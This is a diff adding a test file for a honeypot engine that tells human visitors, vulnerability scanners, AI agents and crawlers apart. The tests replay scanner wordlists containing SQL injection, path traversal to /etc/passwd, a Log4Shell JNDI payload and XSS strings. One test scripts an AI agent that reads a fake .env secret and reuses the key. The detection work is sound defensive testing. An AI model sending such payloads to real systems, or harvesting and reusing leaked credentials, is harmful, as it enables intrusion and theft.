@@ -1,0 +1,230 @@
+// Visitors vs AI agents vs vulnerability scanners, replayed through the real engine.
+import { describe, expect, it } from 'vitest';
+import { grab, hit, makeTrap, type Client } from './helpers.js';
+
+const CHROME: Client = {
+  ip: '203.0.113.50',
+  ua: 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
+  headers: {
+    accept: 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+    'accept-language': 'en-GB,en;q=0.9',
+    'sec-ch-ua': '"Chromium";v="131", "Not_A Brand";v="24"',
+    'sec-fetch-mode': 'navigate',
+    'sec-fetch-site': 'none',
+    'sec-fetch-dest': 'document',
+  },
+};
+
+const SCAN_PATHS = [
+  '/wp-login.php',
+  '/xmlrpc.php',
+  '/wp-admin/install.php',
+  '/.env',
+  '/.env.production',
+  '/.git/config',
+  '/actuator/env',
+  '/actuator/heapdump',
+  '/phpinfo.php',
+  '/server-status',
+  '/api/openapi.json',
+  '/graphql',
+  '/backup/db.sql',
+  '/debug',
+  '/admin',
+  '/login?user=admin%27%20OR%20%271%27%3D%271',
+  '/api/internal/v1/users?file=../../../../etc/passwd',
+  '/api/internal/v1/search?q=${jndi:ldap://x.example/a}',
+  '/admin/users?q=<script>alert(1)</script>',
+  '/.git/HEAD',
+  '/actuator/mappings',
+  '/wp-content/debug.log',
+  '/config.json',
+  '/.well-known/mcp.json',
+];
+
+async function session(trap: ReturnType<typeof makeTrap>['trap']) {
+  const list = await trap.storage.listSessions();
+  return (await trap.getSession(list[0]!.id))!;
+}
+
+describe('classification: who is this?', () => {
+  it('vulnerability scanner: wordlist across stacks, payloads, parallel, tool named', async () => {
+    const { trap } = makeTrap();
+    const c: Client = {
+      ip: '198.51.100.20',
+      ua: 'Mozilla/5.0 (compatible; Nuclei - Open-source project (github.com/projectdiscovery/nuclei))',
+    };
+    for (const p of SCAN_PATHS) await hit(trap, { ...c }, p); // no cookie kept, clock never advances: parallel
+    const s = await session(trap);
+    expect(s.score.category).toBe('scanner');
+    expect(s.score.confidence).toBe('high');
+    expect(s.score.tool).toBe('Nuclei');
+    expect(s.signals.payloadKinds).toEqual(
+      expect.arrayContaining([
+        'SQL injection',
+        'path traversal',
+        'Log4Shell / JNDI',
+        'cross-site scripting',
+      ]),
+    );
+    expect(s.signals.stacks!.length).toBeGreaterThanOrEqual(5);
+    expect(s.score.evidence!.scanner).toBeGreaterThan(s.score.evidence!['ai-agent']);
+  });
+
+  it('scanner with a spoofed browser User-Agent is still a scanner', async () => {
+    const { trap } = makeTrap();
+    const c: Client = { ip: '198.51.100.21', ua: CHROME.ua };
+    for (const p of SCAN_PATHS) await hit(trap, { ...c }, p);
+    const s = await session(trap);
+    expect(s.score.category).toBe('scanner');
+    expect(s.score.tool).toBeUndefined();
+  });
+
+  it('human visitor: real browser, JavaScript ran, a couple of requests', async () => {
+    const { trap, clock } = makeTrap();
+    const c = { ...CHROME, headers: { ...CHROME.headers } };
+    const page = await hit(trap, c, '/wp-login.php');
+    expect(page.body).toContain('sendBeacon');
+    clock.t += 3000;
+    await hit(trap, c, '/static/js/rum/collect', {
+      method: 'POST',
+      body: JSON.stringify({ t: clock.t, p: '/wp-login.php' }),
+      contentType: 'text/plain;charset=UTF-8',
+    });
+    clock.t += 8000;
+    await hit(trap, c, '/admin');
+    const s = await session(trap);
+    expect(s.score.category).toBe('human');
+    expect(s.score.confidence).toBe('high');
+    expect(s.score.categoryReasons!.human.map((r) => r.detail).join(' ')).toMatch(
+      /JavaScript actually ran/,
+    );
+  });
+
+  it('AI agent: reads content, reuses credentials, works through the flow', async () => {
+    const { trap, clock } = makeTrap();
+    const c: Client = { ip: '203.0.113.60', ua: 'python-httpx/0.27' };
+    const env = await hit(trap, c, '/.env');
+    clock.t += 6000;
+    const sub = await hit(trap, c, '/login', {
+      method: 'POST',
+      body: 'username=admin&password=x',
+      contentType: 'application/x-www-form-urlencoded',
+    });
+    clock.t += 7000;
+    await hit(trap, c, grab(sub.body, /fallback flow at (\S+)<\/p>/));
+    clock.t += 5000;
+    await hit(trap, c, '/api/internal/v1/users', {
+      headers: { 'x-api-key': grab(env.body, /INTERNAL_API_KEY=(\S+)/) },
+    });
+    const s = await session(trap);
+    expect(s.score.category).toBe('ai-agent');
+    expect(s.score.confidence).toBe('high');
+    expect(s.score.classification).toBe('llm-agent'); // legacy label still consistent
+  });
+
+  it('crawler: an AI crawler that ignores robots.txt', async () => {
+    const { trap } = makeTrap({ robots: { serve: true } });
+    const c: Client = {
+      ip: '203.0.113.70',
+      ua: 'Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko; compatible; GPTBot/1.2; +https://openai.com/gptbot)',
+    };
+    await hit(trap, c, '/robots.txt');
+    await hit(trap, c, '/api/openapi.json');
+    const s = await session(trap);
+    expect(s.score.category).toBe('crawler');
+    expect(s.score.tool).toBe('OpenAI crawler');
+  });
+
+  it('a single anonymous request stays unclassified', async () => {
+    const { trap } = makeTrap();
+    await hit(trap, { ip: '203.0.113.80', ua: 'curl/8.5' }, '/.env');
+    const s = await session(trap);
+    expect(s.score.category).toBe('unclassified');
+  });
+
+  it('decoy host: wordlist misses count as scanner evidence', async () => {
+    const { trap } = makeTrap();
+    const misses = [
+      '/cgi-bin/luci',
+      '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php',
+      '/HNAP1',
+      '/.aws/credentials',
+      '/solr/admin/info/system',
+      '/manager/html',
+      '/boaform/admin/formLogin',
+      '/owa/auth/logon.aspx',
+    ];
+    const req = (p: string) =>
+      new Request(`https://decoy.test${p}`, { headers: { 'user-agent': 'Mozilla/5.0 zgrab/0.x' } });
+    for (let i = 0; i < 4; i++)
+      for (const p of misses) await trap.recordMiss(req(`${p}?n=${i}`), { ip: '198.51.100.30' });
+    const s = await session(trap);
+    expect(s.signals.misses).toBe(32);
+    expect(s.score.category).toBe('scanner');
+    expect(s.score.tool).toBe('ZGrab');
+  });
+
+  it('emits one "classified" alert per category reached, with the category on events', async () => {
+    const { trap, events } = makeTrap();
+    const c: Client = { ip: '198.51.100.22', ua: 'sqlmap/1.8.5#stable (https://sqlmap.org)' };
+    for (const p of SCAN_PATHS) await hit(trap, { ...c }, p);
+    const classified = events.filter((e) => e.alert?.rule === 'classified');
+    expect(classified).toHaveLength(1);
+    expect(classified[0]!.alert!.message).toMatch(/vulnerability scanner \(sqlmap\)/);
+    expect(events.filter((e) => e.type === 'request').at(-1)!.category).toBe('scanner');
+  });
+
+  it('real-site traffic is counted, never stored per visitor', async () => {
+    const { trap } = makeTrap();
+    for (const ip of ['192.0.2.1', '192.0.2.2', '192.0.2.1'])
+      await trap.handle(new Request('https://x.test/products'), { ip });
+    await hit(trap, { ip: '192.0.2.9', ua: 'curl/8' }, '/.env');
+    expect(trap.trafficStats()).toMatchObject({
+      appRequests: 3,
+      appVisitorsToday: 2,
+      trapRequests: 1,
+    });
+    expect(await trap.storage.listSessions()).toHaveLength(1); // only the trap visitor
+  });
+});
+
+describe('parallel requests from one client', () => {
+  it('are all recorded (no lost updates) and still detected as parallel', async () => {
+    const { createAgentTrap } = await import('../src/index.js');
+    let resolveSleep: (() => void)[] = [];
+    const trap = createAgentTrap(
+      { secret: 's'.repeat(16), delay: { minMs: 1000, maxMs: 1000 } },
+      {
+        sinks: [],
+        // Responses are held until we release them, like a real drip delay.
+        sleep: () => new Promise<void>((r) => resolveSleep.push(r)),
+      },
+    );
+    const ua = {
+      'user-agent':
+        'Mozilla/5.0 (compatible; Nuclei - Open-source project (github.com/projectdiscovery/nuclei))',
+    };
+    const paths = [
+      '/.env',
+      '/.git/config',
+      '/wp-login.php',
+      '/actuator/env',
+      '/phpinfo.php',
+      '/server-status',
+      '/graphql',
+      '/debug',
+    ];
+    const inflight = paths.map((p) =>
+      trap.handle(new Request(`https://x.test${p}`, { headers: ua }), { ip: '198.51.100.40' }),
+    );
+    await new Promise((r) => setTimeout(r, 50));
+    expect(resolveSleep.length).toBe(paths.length); // all 8 waiting in the delay at the same time
+    resolveSleep.forEach((r) => r());
+    await Promise.all(inflight);
+    const s = (await trap.getSession((await trap.storage.listSessions())[0]!.id))!;
+    expect(s.requestCount).toBe(paths.length);
+    expect(s.signals.parallelRequests).toBe(paths.length - 1);
+    resolveSleep = [];
+  });
+});
